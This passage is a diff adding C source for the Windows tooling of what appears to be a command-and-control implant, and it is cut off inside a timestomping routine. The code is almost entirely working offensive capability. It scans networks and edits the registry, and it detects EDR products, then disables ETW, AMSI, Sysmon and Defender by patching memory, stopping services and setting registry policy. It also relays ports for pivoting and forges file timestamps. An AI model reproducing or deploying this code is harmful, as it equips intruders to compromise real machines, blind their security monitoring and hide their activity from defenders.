@@ -1,0 +1,2229 @@
+#include "builtin_tools.h"
+
+#ifdef _WIN32
+#include <winsock2.h>
+#include <ws2tcpip.h>
+#include <windows.h>
+#include <tlhelp32.h>
+#include <iphlpapi.h>
+#include <stdio.h>
+#include <stdlib.h>
+#include <string.h>
+#include <stdarg.h>
+
+#pragma comment(lib, "advapi32.lib")
+#pragma comment(lib, "iphlpapi.lib")
+#include <winhttp.h>
+#include "winhttp_dynamic.h"
+
+#include "c2_exfil.h"
+
+/* ── helpers ─────────────────────────────────────────────────────── */
+
+void bt_emit_str(bt_emit_fn emit, const char *s) {
+    emit(s, (int)strlen(s));
+}
+
+void bt_emit_fmt(bt_emit_fn emit, const char *fmt, ...) {
+    char buf[4096];
+    va_list ap;
+    va_start(ap, fmt);
+    int n = vsnprintf(buf, sizeof(buf), fmt, ap);
+    va_end(ap);
+    if (n > 0) emit(buf, n);
+}
+
+static int starts(const char *s, const char *prefix) {
+    return strncmp(s, prefix, strlen(prefix)) == 0;
+}
+
+static const char *skip_ws(const char *s) {
+    while (*s == ' ' || *s == '\t') s++;
+    return s;
+}
+
+static int bt_icontains(const char *hay, const char *needle) {
+    size_t hlen = strlen(hay), nlen = strlen(needle);
+    if (nlen > hlen) return 0;
+    for (size_t i = 0; i <= hlen - nlen; i++) {
+        if (_strnicmp(hay + i, needle, nlen) == 0) return 1;
+    }
+    return 0;
+}
+
+static int enable_privilege(const char *priv_name) {
+    HANDLE tok;
+    if (!OpenProcessToken(GetCurrentProcess(),
+            TOKEN_ADJUST_PRIVILEGES | TOKEN_QUERY, &tok))
+        return 0;
+    TOKEN_PRIVILEGES tp;
+    tp.PrivilegeCount = 1;
+    tp.Privileges[0].Attributes = SE_PRIVILEGE_ENABLED;
+    if (!LookupPrivilegeValueA(NULL, priv_name, &tp.Privileges[0].Luid)) {
+        CloseHandle(tok);
+        return 0;
+    }
+    BOOL ok = AdjustTokenPrivileges(tok, FALSE, &tp, 0, NULL, NULL);
+    CloseHandle(tok);
+    return ok && GetLastError() == ERROR_SUCCESS;
+}
+
+static DWORD find_pid_by_name(const char *name) {
+    HANDLE snap = CreateToolhelp32Snapshot(TH32CS_SNAPPROCESS, 0);
+    if (snap == INVALID_HANDLE_VALUE) return 0;
+    PROCESSENTRY32 pe = { .dwSize = sizeof(pe) };
+    DWORD pid = 0;
+    if (Process32First(snap, &pe)) {
+        do {
+            if (_stricmp(pe.szExeFile, name) == 0) {
+                pid = pe.th32ProcessID;
+                break;
+            }
+        } while (Process32Next(snap, &pe));
+    }
+    CloseHandle(snap);
+    return pid;
+}
+
+static HKEY parse_hive(const char *s, const char **subkey_out) {
+    struct { const char *name; HKEY key; } hives[] = {
+        {"HKLM\\",  HKEY_LOCAL_MACHINE},
+        {"HKCU\\",  HKEY_CURRENT_USER},
+        {"HKCR\\",  HKEY_CLASSES_ROOT},
+        {"HKU\\",   HKEY_USERS},
+        {"HKCC\\",  HKEY_CURRENT_CONFIG},
+        {"HKEY_LOCAL_MACHINE\\",  HKEY_LOCAL_MACHINE},
+        {"HKEY_CURRENT_USER\\",   HKEY_CURRENT_USER},
+        {"HKEY_CLASSES_ROOT\\",   HKEY_CLASSES_ROOT},
+        {"HKEY_USERS\\",          HKEY_USERS},
+        {NULL, NULL}
+    };
+    for (int i = 0; hives[i].name; i++) {
+        int len = (int)strlen(hives[i].name);
+        if (_strnicmp(s, hives[i].name, len) == 0) {
+            *subkey_out = s + len;
+            return hives[i].key;
+        }
+    }
+    *subkey_out = s;
+    return NULL;
+}
+
+
+
+
+
+
+
+/* ── network scanner ─────────────────────────────────────────────── */
+
+static void bt_scan_arp(bt_emit_fn emit) {
+    bt_emit_str(emit, "[*] ARP scanning local subnets...\r\n");
+
+    ULONG buf_sz = 0;
+    GetAdaptersInfo(NULL, &buf_sz);
+    IP_ADAPTER_INFO *adapters = (IP_ADAPTER_INFO *)malloc(buf_sz);
+    if (!adapters || GetAdaptersInfo(adapters, &buf_sz) != NO_ERROR) {
+        free(adapters);
+        bt_emit_str(emit, "[!] GetAdaptersInfo failed\r\n");
+        return;
+    }
+
+    IP_ADAPTER_INFO *a = adapters;
+    while (a) {
+        DWORD ip = inet_addr(a->IpAddressList.IpAddress.String);
+        DWORD mask = inet_addr(a->IpAddressList.IpMask.String);
+        if (ip == 0 || ip == INADDR_NONE || mask == 0) { a = a->Next; continue; }
+
+        DWORD net = ip & mask;
+        DWORD bcast = net | ~mask;
+        int count = 0;
+
+        bt_emit_fmt(emit, "[*] Scanning %s/%s ...\r\n",
+            a->IpAddressList.IpAddress.String, a->IpAddressList.IpMask.String);
+
+        for (DWORD h = ntohl(net) + 1; h < ntohl(bcast) && count < 1024; h++) {
+            DWORD target = htonl(h);
+            ULONG mac[2] = {0};
+            ULONG mac_len = 6;
+            if (SendARP(target, ip, mac, &mac_len) == NO_ERROR) {
+                struct in_addr addr;
+                addr.S_un.S_addr = target;
+                unsigned char *m = (unsigned char *)mac;
+                bt_emit_fmt(emit, "  %s  %02X:%02X:%02X:%02X:%02X:%02X\r\n",
+                    inet_ntoa(addr), m[0], m[1], m[2], m[3], m[4], m[5]);
+                count++;
+            }
+        }
+        bt_emit_fmt(emit, "[*] %d hosts found on %s\r\n", count, a->Description);
+        a = a->Next;
+    }
+    free(adapters);
+}
+
+static void bt_scan_tcp(bt_emit_fn emit, const char *args) {
+    char target[256] = "";
+    char port_str[512] = "21,22,80,135,139,443,445,1433,3306,3389,5432,5985,8080,8443";
+
+    if (sscanf(args, "%255s %511[^\r\n]", target, port_str) < 1) {
+        bt_emit_str(emit, "Usage: !scan <ip/cidr> [port1,port2,...]\r\n");
+        return;
+    }
+
+    int ports[128], nports = 0;
+    char *tok = strtok(port_str, ",");
+    while (tok && nports < 128) {
+        ports[nports++] = atoi(tok);
+        tok = strtok(NULL, ",");
+    }
+
+    /* parse CIDR or single IP */
+    char base_ip[64] = "";
+    int prefix = 32;
+    char *slash = strchr(target, '/');
+    if (slash) {
+        *slash = '\0';
+        prefix = atoi(slash + 1);
+        if (prefix < 8) prefix = 8;
+        if (prefix > 32) prefix = 32;
+    }
+    strncpy(base_ip, target, sizeof(base_ip) - 1);
+
+    DWORD base = ntohl(inet_addr(base_ip));
+    DWORD mask = prefix == 32 ? 0xFFFFFFFF : (0xFFFFFFFF << (32 - prefix));
+    DWORD net = base & mask;
+    DWORD start = prefix == 32 ? base : net + 1;
+    DWORD end   = prefix == 32 ? base : (net | ~mask) - 1;
+    DWORD total = end - start + 1;
+    if (total > 65536) {
+        bt_emit_str(emit, "[!] Range too large (max /16)\r\n");
+        return;
+    }
+
+    bt_emit_fmt(emit, "[*] Scanning %lu hosts, %d ports...\r\n", total, nports);
+
+    for (DWORD h = start; h <= end; h++) {
+        struct in_addr addr;
+        addr.S_un.S_addr = htonl(h);
+        int any_open = 0;
+
+        for (int p = 0; p < nports; p++) {
+            SOCKET s = socket(AF_INET, SOCK_STREAM, IPPROTO_TCP);
+            if (s == INVALID_SOCKET) continue;
+
+            unsigned long nonblock = 1;
+            ioctlsocket(s, FIONBIO, &nonblock);
+
+            struct sockaddr_in sa;
+            sa.sin_family = AF_INET;
+            sa.sin_addr = addr;
+            sa.sin_port = htons((unsigned short)ports[p]);
+
+            connect(s, (struct sockaddr *)&sa, sizeof(sa));
+
+            fd_set wfds;
+            FD_ZERO(&wfds);
+            FD_SET(s, &wfds);
+            struct timeval tv = { 0, 300000 }; /* 300ms timeout */
+
+            if (select(0, NULL, &wfds, NULL, &tv) > 0) {
+                int err = 0;
+                int elen = sizeof(err);
+                getsockopt(s, SOL_SOCKET, SO_ERROR, (char *)&err, &elen);
+                if (err == 0) {
+                    bt_emit_fmt(emit, "  %s:%d OPEN\r\n", inet_ntoa(addr), ports[p]);
+                    any_open = 1;
+                }
+            }
+            closesocket(s);
+        }
+    }
+    bt_emit_str(emit, "[*] Scan complete\r\n");
+}
+
+/* ── registry operations ─────────────────────────────────────────── */
+
+static void bt_reg_query(bt_emit_fn emit, const char *args) {
+    char keypath[512] = "", valuename[256] = "";
+    sscanf(args, "%511s %255[^\r\n]", keypath, valuename);
+
+    if (!keypath[0]) {
+        bt_emit_str(emit, "Usage: !reg query <HKLM\\path> [valuename]\r\n");
+        return;
+    }
+
+    const char *subkey;
+    HKEY hive = parse_hive(keypath, &subkey);
+    if (!hive) {
+        bt_emit_str(emit, "[!] Unknown hive. Use HKLM\\, HKCU\\, HKCR\\, HKU\\\r\n");
+        return;
+    }
+
+    HKEY hkey;
+    if (RegOpenKeyExA(hive, subkey, 0, KEY_READ, &hkey) != ERROR_SUCCESS) {
+        bt_emit_fmt(emit, "[!] Failed to open key: %s\r\n", keypath);
+        return;
+    }
+
+    if (valuename[0]) {
+        BYTE data[4096];
+        DWORD type, dlen = sizeof(data);
+        if (RegQueryValueExA(hkey, valuename, NULL, &type, data, &dlen) == ERROR_SUCCESS) {
+            switch (type) {
+                case REG_SZ:
+                case REG_EXPAND_SZ:
+                    bt_emit_fmt(emit, "%s = \"%s\" (REG_SZ)\r\n", valuename, (char *)data);
+                    break;
+                case REG_DWORD:
+                    bt_emit_fmt(emit, "%s = 0x%08lx (%lu) (REG_DWORD)\r\n",
+                        valuename, *(DWORD *)data, *(DWORD *)data);
+                    break;
+                case REG_QWORD:
+                    bt_emit_fmt(emit, "%s = 0x%016llx (REG_QWORD)\r\n",
+                        valuename, *(unsigned long long *)data);
+                    break;
+                case REG_BINARY:
+                    bt_emit_fmt(emit, "%s = (REG_BINARY, %lu bytes)\r\n", valuename, dlen);
+                    break;
+                default:
+                    bt_emit_fmt(emit, "%s = (type %lu, %lu bytes)\r\n", valuename, type, dlen);
+            }
+        } else {
+            bt_emit_fmt(emit, "[!] Value not found: %s\r\n", valuename);
+        }
+    } else {
+        /* enumerate subkeys */
+        char name[256];
+        DWORD idx = 0, nsz;
+        bt_emit_fmt(emit, "[*] Subkeys of %s:\r\n", keypath);
+        while ((nsz = sizeof(name)),
+               RegEnumKeyExA(hkey, idx++, name, &nsz, NULL, NULL, NULL, NULL) == ERROR_SUCCESS) {
+            bt_emit_fmt(emit, "  [KEY] %s\r\n", name);
+        }
+        /* enumerate values */
+        idx = 0;
+        DWORD type;
+        while ((nsz = sizeof(name)),
+               RegEnumValueA(hkey, idx++, name, &nsz, NULL, &type, NULL, NULL) == ERROR_SUCCESS) {
+            const char *tname = type == REG_SZ ? "REG_SZ" :
+                                type == REG_DWORD ? "REG_DWORD" :
+                                type == REG_QWORD ? "REG_QWORD" :
+                                type == REG_BINARY ? "REG_BINARY" :
+                                type == REG_EXPAND_SZ ? "REG_EXPAND_SZ" :
+                                type == REG_MULTI_SZ ? "REG_MULTI_SZ" : "?";
+            bt_emit_fmt(emit, "  [VAL] %-30s %s\r\n", name, tname);
+        }
+    }
+    RegCloseKey(hkey);
+}
+
+static void bt_reg_set(bt_emit_fn emit, const char *args) {
+    char keypath[512] = "", valuename[256] = "", typestr[32] = "", data_str[1024] = "";
+    if (sscanf(args, "%511s %255s %31s %1023[^\r\n]", keypath, valuename, typestr, data_str) < 4) {
+        bt_emit_str(emit, "Usage: !reg set <HKLM\\path> <value> <REG_SZ|REG_DWORD> <data>\r\n");
+        return;
+    }
+
+    const char *subkey;
+    HKEY hive = parse_hive(keypath, &subkey);
+    if (!hive) { bt_emit_str(emit, "[!] Unknown hive\r\n"); return; }
+
+    HKEY hkey;
+    if (RegCreateKeyExA(hive, subkey, 0, NULL, 0, KEY_SET_VALUE, NULL, &hkey, NULL) != ERROR_SUCCESS) {
+        bt_emit_fmt(emit, "[!] Failed to create/open key\r\n");
+        return;
+    }
+
+    LONG rc;
+    if (_stricmp(typestr, "REG_SZ") == 0 || _stricmp(typestr, "sz") == 0) {
+        rc = RegSetValueExA(hkey, valuename, 0, REG_SZ,
+                           (BYTE *)data_str, (DWORD)strlen(data_str) + 1);
+    } else if (_stricmp(typestr, "REG_DWORD") == 0 || _stricmp(typestr, "dword") == 0) {
+        DWORD val = strtoul(data_str, NULL, 0);
+        rc = RegSetValueExA(hkey, valuename, 0, REG_DWORD, (BYTE *)&val, sizeof(val));
+    } else {
+        bt_emit_str(emit, "[!] Supported types: REG_SZ, REG_DWORD\r\n");
+        RegCloseKey(hkey);
+        return;
+    }
+
+    if (rc == ERROR_SUCCESS)
+        bt_emit_fmt(emit, "[+] Set %s\\%s = %s\r\n", keypath, valuename, data_str);
+    else
+        bt_emit_fmt(emit, "[!] RegSetValueEx failed: %ld\r\n", rc);
+    RegCloseKey(hkey);
+}
+
+static void bt_reg_del(bt_emit_fn emit, const char *args) {
+    char keypath[512] = "", valuename[256] = "";
+    sscanf(args, "%511s %255[^\r\n]", keypath, valuename);
+
+    if (!keypath[0]) {
+        bt_emit_str(emit, "Usage: !reg del <HKLM\\path> [valuename]\r\n");
+        return;
+    }
+
+    const char *subkey;
+    HKEY hive = parse_hive(keypath, &subkey);
+    if (!hive) { bt_emit_str(emit, "[!] Unknown hive\r\n"); return; }
+
+    if (valuename[0]) {
+        HKEY hkey;
+        if (RegOpenKeyExA(hive, subkey, 0, KEY_SET_VALUE, &hkey) == ERROR_SUCCESS) {
+            if (RegDeleteValueA(hkey, valuename) == ERROR_SUCCESS)
+                bt_emit_fmt(emit, "[+] Deleted value: %s\\%s\r\n", keypath, valuename);
+            else
+                bt_emit_str(emit, "[!] RegDeleteValue failed\r\n");
+            RegCloseKey(hkey);
+        } else {
+            bt_emit_str(emit, "[!] Failed to open key\r\n");
+        }
+    } else {
+        if (RegDeleteTreeA(hive, subkey) == ERROR_SUCCESS)
+            bt_emit_fmt(emit, "[+] Deleted key tree: %s\r\n", keypath);
+        else
+            bt_emit_str(emit, "[!] RegDeleteTree failed\r\n");
+    }
+}
+
+/* ── EDR / Sysmon blind ──────────────────────────────────────────── */
+
+static void bt_edr_list(bt_emit_fn emit) {
+    static const struct { const char *proc; const char *product; } edr_map[] = {
+        {"MsMpEng.exe",          "Windows Defender"},
+        {"MsSense.exe",          "Defender for Endpoint"},
+        {"SenseIR.exe",          "Defender for Endpoint (IR)"},
+        {"SenseCncProxy.exe",    "Defender for Endpoint"},
+        {"cb.exe",               "Carbon Black"},
+        {"CbDefense.exe",        "Carbon Black Defense"},
+        {"RepMgr.exe",           "Carbon Black"},
+        {"CSFalconService.exe",  "CrowdStrike Falcon"},
+        {"CSFalconContainer.exe","CrowdStrike Falcon"},
+        {"SentinelAgent.exe",    "SentinelOne"},
+        {"SentinelServiceHost.exe","SentinelOne"},
+        {"coreServiceShell.exe", "Trend Micro"},
+        {"avp.exe",              "Kaspersky"},
+        {"kavtray.exe",          "Kaspersky"},
+        {"bdagent.exe",          "BitDefender"},
+        {"savservice.exe",       "Sophos"},
+        {"SophosAgent.exe",      "Sophos"},
+        {"hmpalert.exe",         "Sophos Intercept X"},
+        {"CylanceSvc.exe",       "Cylance"},
+        {"xagt.exe",             "FireEye/Trellix"},
+        {"elastic-agent.exe",    "Elastic Agent"},
+        {"filebeat.exe",         "Elastic Filebeat"},
+        {"winlogbeat.exe",       "Elastic Winlogbeat"},
+        {"osqueryd.exe",         "osquery"},
+        {"sysmon.exe",           "Sysmon"},
+        {"Sysmon64.exe",         "Sysmon (64-bit)"},
+        {"dsa.exe",              "Deep Security Agent"},
+        {"taniumclient.exe",     "Tanium"},
+        {"PanGPA.exe",           "Palo Alto GlobalProtect"},
+        {"cyserver.exe",         "Cybereason"},
+        {"FRAgentSvc.exe",       "FortiEDR"},
+        {NULL, NULL}
+    };
+
+    bt_emit_str(emit, "[*] Security products detected:\r\n");
+
+    HANDLE snap = CreateToolhelp32Snapshot(TH32CS_SNAPPROCESS, 0);
+    if (snap == INVALID_HANDLE_VALUE) return;
+
+    PROCESSENTRY32 pe = { .dwSize = sizeof(pe) };
+    int found = 0;
+    if (Process32First(snap, &pe)) {
+        do {
+            for (int i = 0; edr_map[i].proc; i++) {
+                if (_stricmp(pe.szExeFile, edr_map[i].proc) == 0) {
+                    bt_emit_fmt(emit, "  [!] %-28s %-30s PID %lu\r\n",
+                        edr_map[i].product, pe.szExeFile, pe.th32ProcessID);
+                    found++;
+                }
+            }
+        } while (Process32Next(snap, &pe));
+    }
+    CloseHandle(snap);
+
+    if (!found)
+        bt_emit_str(emit, "  (none detected)\r\n");
+
+    /* check Windows Firewall */
+    HKEY fwkey;
+    if (RegOpenKeyExA(HKEY_LOCAL_MACHINE,
+            "SYSTEM\\CurrentControlSet\\Services\\SharedAccess\\Parameters\\FirewallPolicy\\StandardProfile",
+            0, KEY_READ, &fwkey) == ERROR_SUCCESS) {
+        DWORD enabled = 0, sz = sizeof(enabled);
+        RegQueryValueExA(fwkey, "EnableFirewall", NULL, NULL, (BYTE *)&enabled, &sz);
+        bt_emit_fmt(emit, "  Firewall: %s\r\n", enabled ? "ENABLED" : "DISABLED");
+        RegCloseKey(fwkey);
+    }
+}
+
+typedef NTSTATUS (NTAPI *pNtTraceControl)(ULONG, void*, ULONG, void*, ULONG, PULONG);
+
+static void bt_edr_blind(bt_emit_fn emit) {
+    bt_emit_str(emit, "[!] WARNING: HIGH chance of Tamper Protection detection — Defender may block and alert on this action.\r\n");
+    int actions = 0;
+
+    /* 1. Patch EtwEventWrite in ntdll to ret */
+    HMODULE ntdll = GetModuleHandleA("ntdll.dll");
+    if (ntdll) {
+        void *etw = (void *)GetProcAddress(ntdll, "EtwEventWrite");
+        if (etw) {
+            DWORD old;
+            unsigned char patch[] = { 0xC3 }; /* ret */
+            if (VirtualProtect(etw, sizeof(patch), PAGE_EXECUTE_READWRITE, &old)) {
+                memcpy(etw, patch, sizeof(patch));
+                VirtualProtect(etw, sizeof(patch), old, &old);
+                bt_emit_str(emit, "[+] Patched EtwEventWrite\r\n");
+                actions++;
+            }
+        }
+
+        /* patch NtTraceEvent too */
+        void *nte = (void *)GetProcAddress(ntdll, "NtTraceEvent");
+        if (nte) {
+            DWORD old;
+            unsigned char patch[] = { 0x33, 0xC0, 0xC3 }; /* xor eax,eax; ret */
+            if (VirtualProtect(nte, sizeof(patch), PAGE_EXECUTE_READWRITE, &old)) {
+                memcpy(nte, patch, sizeof(patch));
+                VirtualProtect(nte, sizeof(patch), old, &old);
+                bt_emit_str(emit, "[+] Patched NtTraceEvent\r\n");
+                actions++;
+            }
+        }
+    }
+
+    /* 2. Patch AmsiScanBuffer if loaded */
+    HMODULE amsi = GetModuleHandleA("amsi.dll");
+    if (amsi) {
+        void *scan = (void *)GetProcAddress(amsi, "AmsiScanBuffer");
+        if (scan) {
+            DWORD old;
+            /* mov eax, 0x80070057 (E_INVALIDARG); ret */
+            unsigned char patch[] = { 0xB8, 0x57, 0x00, 0x07, 0x80, 0xC2, 0x18, 0x00 };
+            if (VirtualProtect(scan, sizeof(patch), PAGE_EXECUTE_READWRITE, &old)) {
+                memcpy(scan, patch, sizeof(patch));
+                VirtualProtect(scan, sizeof(patch), old, &old);
+                bt_emit_str(emit, "[+] Patched AmsiScanBuffer\r\n");
+                actions++;
+            }
+        }
+    }
+
+    /* 3. Try to stop Sysmon service */
+    enable_privilege("SeDebugPrivilege");
+    SC_HANDLE scm = OpenSCManagerA(NULL, NULL, SC_MANAGER_ALL_ACCESS);
+    if (scm) {
+        static const char *svc_names[] = { "Sysmon", "Sysmon64", NULL };
+        for (int i = 0; svc_names[i]; i++) {
+            SC_HANDLE svc = OpenServiceA(scm, svc_names[i], SERVICE_STOP | SERVICE_CHANGE_CONFIG);
+            if (svc) {
+                SERVICE_STATUS ss;
+                ControlService(svc, SERVICE_CONTROL_STOP, &ss);
+                ChangeServiceConfigA(svc, SERVICE_NO_CHANGE, SERVICE_DISABLED,
+                    SERVICE_NO_CHANGE, NULL, NULL, NULL, NULL, NULL, NULL, NULL);
+                bt_emit_fmt(emit, "[+] Stopped & disabled %s\r\n", svc_names[i]);
+                CloseServiceHandle(svc);
+                actions++;
+            }
+        }
+
+        /* 4. Try to disable Defender realtime monitoring */
+        SC_HANDLE wdSvc = OpenServiceA(scm, "WinDefend", SERVICE_STOP | SERVICE_CHANGE_CONFIG);
+        if (wdSvc) {
+            SERVICE_STATUS ss;
+            ControlService(wdSvc, SERVICE_CONTROL_STOP, &ss);
+            bt_emit_str(emit, "[+] Attempted to stop WinDefend\r\n");
+            CloseServiceHandle(wdSvc);
+            actions++;
+        }
+        CloseServiceHandle(scm);
+    }
+
+    /* 5. Defender realtime via registry */
+    HKEY defkey;
+    if (RegCreateKeyExA(HKEY_LOCAL_MACHINE,
+            "SOFTWARE\\Policies\\Microsoft\\Windows Defender\\Real-Time Protection",
+            0, NULL, 0, KEY_SET_VALUE, NULL, &defkey, NULL) == ERROR_SUCCESS) {
+        DWORD one = 1;
+        RegSetValueExA(defkey, "DisableRealtimeMonitoring", 0, REG_DWORD, (BYTE *)&one, sizeof(one));
+        RegSetValueExA(defkey, "DisableBehaviorMonitoring", 0, REG_DWORD, (BYTE *)&one, sizeof(one));
+        RegSetValueExA(defkey, "DisableScanOnRealtimeEnable", 0, REG_DWORD, (BYTE *)&one, sizeof(one));
+        RegSetValueExA(defkey, "DisableOnAccessProtection", 0, REG_DWORD, (BYTE *)&one, sizeof(one));
+        RegCloseKey(defkey);
+        bt_emit_str(emit, "[+] Set Defender disable policies in registry\r\n");
+        actions++;
+    }
+
+    /* 6. Unload Sysmon minifilter driver */
+    typedef HRESULT (WINAPI *pFilterUnload)(LPCWSTR);
+    HMODULE fltlib = LoadLibraryA("fltlib.dll");
+    if (fltlib) {
+        pFilterUnload FilterUnload = (pFilterUnload)GetProcAddress(fltlib, "FilterUnload");
+        if (FilterUnload) {
+            if (SUCCEEDED(FilterUnload(L"SysmonDrv"))) {
+                bt_emit_str(emit, "[+] Unloaded SysmonDrv minifilter\r\n");
+                actions++;
+            }
+        }
+        FreeLibrary(fltlib);
+    }
+
+    bt_emit_fmt(emit, "[*] EDR blind complete (%d actions taken)\r\n", actions);
+}
+
+
+
+/* ── port forwarding ─────────────────────────────────────────────── */
+
+#define MAX_FWD 16
+
+typedef struct {
+    int    active;
+    SOCKET listen_sock;
+    DWORD  lport;
+    char   rhost[256];
+    DWORD  rport;
+    HANDLE thread;
+} portfwd_t;
+
+static portfwd_t g_fwd[MAX_FWD] = {0};
+
+static DWORD WINAPI fwd_relay(LPVOID param) {
+    SOCKET *pair = (SOCKET *)param;
+    SOCKET a = pair[0], b = pair[1];
+    free(param);
+
+    char buf[8192];
+    fd_set rfds;
+    while (1) {
+        FD_ZERO(&rfds);
+        FD_SET(a, &rfds);
+        FD_SET(b, &rfds);
+        struct timeval tv = { 30, 0 };
+        int r = select(0, &rfds, NULL, NULL, &tv);
+        if (r <= 0) break;
+        if (FD_ISSET(a, &rfds)) {
+            int n = recv(a, buf, sizeof(buf), 0);
+            if (n <= 0) break;
+            send(b, buf, n, 0);
+        }
+        if (FD_ISSET(b, &rfds)) {
+            int n = recv(b, buf, sizeof(buf), 0);
+            if (n <= 0) break;
+            send(a, buf, n, 0);
+        }
+    }
+    closesocket(a);
+    closesocket(b);
+    return 0;
+}
+
+static DWORD WINAPI fwd_listener(LPVOID param) {
+    portfwd_t *fw = (portfwd_t *)param;
+
+    while (fw->active) {
+        fd_set rfds;
+        FD_ZERO(&rfds);
+        FD_SET(fw->listen_sock, &rfds);
+        struct timeval tv = { 2, 0 };
+        if (select(0, &rfds, NULL, NULL, &tv) <= 0) continue;
+
+        SOCKET client = accept(fw->listen_sock, NULL, NULL);
+        if (client == INVALID_SOCKET) continue;
+
+        /* connect to remote */
+        struct sockaddr_in sa;
+        sa.sin_family = AF_INET;
+        sa.sin_port = htons((unsigned short)fw->rport);
+        sa.sin_addr.S_un.S_addr = inet_addr(fw->rhost);
+        if (sa.sin_addr.S_un.S_addr == INADDR_NONE) {
+            struct addrinfo *res = NULL;
+            if (getaddrinfo(fw->rhost, NULL, NULL, &res) == 0 && res) {
+                sa.sin_addr = ((struct sockaddr_in *)res->ai_addr)->sin_addr;
+                freeaddrinfo(res);
+            }
+        }
+
+        SOCKET remote = socket(AF_INET, SOCK_STREAM, IPPROTO_TCP);
+        if (remote == INVALID_SOCKET) { closesocket(client); continue; }
+
+        if (connect(remote, (struct sockaddr *)&sa, sizeof(sa)) != 0) {
+            closesocket(remote);
+            closesocket(client);
+            continue;
+        }
+
+        SOCKET *pair = (SOCKET *)malloc(sizeof(SOCKET) * 2);
+        pair[0] = client;
+        pair[1] = remote;
+        HANDLE t = CreateThread(NULL, 0, fwd_relay, pair, 0, NULL);
+        if (t) CloseHandle(t);
+    }
+
+    closesocket(fw->listen_sock);
+    fw->listen_sock = INVALID_SOCKET;
+    return 0;
+}
+
+static void bt_portfwd_add(bt_emit_fn emit, const char *args) {
+    DWORD lport = 0, rport = 0;
+    char rhost[256] = "";
+    if (sscanf(args, "%lu %255s %lu", &lport, rhost, &rport) < 3) {
+        bt_emit_str(emit, "Usage: !portfwd add <lport> <rhost> <rport>\r\n");
+        return;
+    }
+
+    int slot = -1;
+    for (int i = 0; i < MAX_FWD; i++) {
+        if (!g_fwd[i].active) { slot = i; break; }
+    }
+    if (slot < 0) {
+        bt_emit_str(emit, "[!] Max forwards reached\r\n");
+        return;
+    }
+
+    SOCKET ls = socket(AF_INET, SOCK_STREAM, IPPROTO_TCP);
+    if (ls == INVALID_SOCKET) {
+        bt_emit_str(emit, "[!] socket() failed\r\n");
+        return;
+    }
+
+    int reuse = 1;
+    setsockopt(ls, SOL_SOCKET, SO_REUSEADDR, (char *)&reuse, sizeof(reuse));
+
+    struct sockaddr_in sa;
+    sa.sin_family = AF_INET;
+    sa.sin_addr.S_un.S_addr = INADDR_ANY;
+    sa.sin_port = htons((unsigned short)lport);
+
+    if (bind(ls, (struct sockaddr *)&sa, sizeof(sa)) != 0) {
+        bt_emit_fmt(emit, "[!] bind(%lu) failed: %d\r\n", lport, WSAGetLastError());
+        closesocket(ls);
+        return;
+    }
+    listen(ls, 5);
+
+    g_fwd[slot].active = 1;
+    g_fwd[slot].listen_sock = ls;
+    g_fwd[slot].lport = lport;
+    strncpy(g_fwd[slot].rhost, rhost, sizeof(g_fwd[slot].rhost) - 1);
+    g_fwd[slot].rport = rport;
+    g_fwd[slot].thread = CreateThread(NULL, 0, fwd_listener, &g_fwd[slot], 0, NULL);
+
+    bt_emit_fmt(emit, "[+] Forward #%d: 0.0.0.0:%lu -> %s:%lu\r\n", slot, lport, rhost, rport);
+}
+
+static void bt_portfwd_list(bt_emit_fn emit) {
+    bt_emit_str(emit, "ID   LOCAL         REMOTE\r\n");
+    bt_emit_str(emit, "---- ------------- -------------------------\r\n");
+    int any = 0;
+    for (int i = 0; i < MAX_FWD; i++) {
+        if (g_fwd[i].active) {
+            bt_emit_fmt(emit, "%-4d 0.0.0.0:%-5lu %s:%lu\r\n",
+                i, g_fwd[i].lport, g_fwd[i].rhost, g_fwd[i].rport);
+            any = 1;
+        }
+    }
+    if (!any) bt_emit_str(emit, "(none)\r\n");
+}
+
+static void bt_portfwd_del(bt_emit_fn emit, int id) {
+    if (id < 0 || id >= MAX_FWD || !g_fwd[id].active) {
+        bt_emit_str(emit, "[!] Invalid forward ID\r\n");
+        return;
+    }
+    g_fwd[id].active = 0;
+    closesocket(g_fwd[id].listen_sock);
+    if (g_fwd[id].thread) {
+        WaitForSingleObject(g_fwd[id].thread, 3000);
+        CloseHandle(g_fwd[id].thread);
+        g_fwd[id].thread = NULL;
+    }
+    bt_emit_fmt(emit, "[+] Forward #%d removed\r\n", id);
+}
+
+/* ── timestomping ───────────────────────────────────────────────── */
+
+typedef struct {
+    union { LONG Status; PVOID Pointer; };
+    ULONG_PTR Information;
+} BT_IO_STATUS_BLOCK;
+
+typedef struct {
+    LARGE_INTEGER CreationTime;
+    LARGE_INTEGER LastAccessTime;
+    LARGE_INTEGER LastWriteTime;
+    LARGE_INTEGER ChangeTime;
+    ULONG         FileAttributes;
+} BT_FILE_BASIC_INFO;
+
+#define BT_FileBasicInformation 4
+
+static void bt_timestomp(bt_emit_fn emit, const char *args) {
+    if (!args || !*args) {
+        bt_emit_str(emit,
+            "Usage: !timestomp <file> <reference_file|YYYY-MM-DD HH:MM:SS>\r\n"
+            "  Copy timestamps from reference or set explicit datetime.\r\n"
+            "  Sets all 4 NTFS timestamps including $SI ChangeTime.\r\n");
+        return;
+    }
+
+    char target[MAX_PATH] = {0}, ref[512] = {0};
+    const char *p = args;
+
+    if (*p == '"') {
+        p++;
+        const char *e = strchr(p, '"');
+        if (!e) { bt_emit_str(emit, "[!] Unterminated quote\r\n"); return; }
+        int len = (int)(e - p);
+        if (len >= MAX_PATH) len = MAX_PATH - 1;
+        memcpy(target, p, len);
+        p = skip_ws(e + 1);
+    } else {
+        int i = 0;
+        while (*p && *p != ' ' && i < MAX_PATH - 1) target[i++] = *p++;
+        p = skip_ws(p);
+    }
+
+    if (*p == '"') {
+        p++;
+        const char *e = strchr(p, '"');
+        if (e) { int len = (int)(e - p); if (len >= (int)sizeof(ref)) len = (int)sizeof(ref) - 1; memcpy(ref, p, len); }
+        else strncpy(ref, p, sizeof(ref) - 1);
+    } else {
+        strncpy(ref, p, sizeof(ref) - 1);
+    }
+    for (int i = (int)strlen(ref) - 1; i >= 0 && (ref[i] == ' ' || ref[i] == '\r' || ref[i] == '\n'); i--)
+        ref[i] = 0;
+
+    if (!target[0] || !ref[0]) {
+        bt_emit_str(emit, "Usage: !timestomp <file> <reference_file|YYYY-MM-DD HH:MM:SS>\r\n");
+        return;
+    }
+
+    typedef LONG (NTAPI *fn_NtSetInfoFile)(HANDLE, BT_IO_STATUS_BLOCK*, void*, ULONG, ULONG);
+    typedef LONG (NTAPI *fn_NtQueryInfoFile)(HANDLE, BT_IO_STATUS_BLOCK*, void*, ULONG, ULONG);
